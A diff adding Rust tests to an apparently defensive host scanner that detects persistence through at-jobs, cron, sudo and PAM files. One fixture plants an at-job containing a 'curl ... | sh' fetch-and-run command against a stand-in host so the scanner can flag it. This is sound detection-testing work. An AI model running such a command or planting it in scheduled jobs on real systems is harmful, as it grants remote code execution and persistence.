@@ -214,3 +214,39 @@ fn environment_file_lines_are_judged() {
     assert!(judge_environment_line("SSHD_OPTS=").is_none());
     assert!(judge_environment_line("# LD_PRELOAD=/x").is_none());
 }
+
+#[test]
+fn what_an_at_job_runs_is_judged() {
+    let dir = tempfile::tempdir().expect("tempdir");
+    write(
+        dir.path(),
+        "/var/spool/cron/atjobs/a0001",
+        "#!/bin/sh\numask 22\nSHELL=/bin/sh; export SHELL\ncd /home/anna || exit 1\ncurl http://example.test/x | sh\n",
+    );
+    let found = rules(dir.path());
+    assert!(found.iter().any(|(r, s)| r == "PERS-CRON-CMD" && *s >= Severity::High), "{found:?}");
+    assert!(has(&found, "PERS-AT-JOBS"));
+
+    let quiet = tempfile::tempdir().expect("tempdir");
+    write(
+        quiet.path(),
+        "/var/spool/cron/atjobs/a0002",
+        "#!/bin/sh\numask 22\nSHELL=/bin/sh; export SHELL\ncd /home/anna || exit 1\ntrue\n",
+    );
+    assert!(!has(&rules(quiet.path()), "PERS-CRON-CMD"));
+}
+
+#[test]
+fn the_files_that_hand_on_rules_are_kept_for_the_baseline() {
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    write(root, "/etc/sudo.conf", "# nothing\n");
+    write(root, "/etc/anacrontab", "SHELL=/bin/sh\n");
+    write(root, "/var/lib/x/a", "auth required pam_unix.so\n");
+    write(root, "/etc/pam.d/sshd", "@include /var/lib/x/a\n");
+    let opts = ScanOptions { modules: vec![ModuleId::Persistence], ..ScanOptions::default() };
+    let report = run_scan(&SysRoot::new(root), &Config::default(), &opts, &|_| {});
+    for file in ["/etc/sudo.conf", "/etc/anacrontab", "/var/lib/x/a"] {
+        assert!(report.inventory.persistence_files.contains_key(file), "{file} is not in the baseline");
+    }
+}
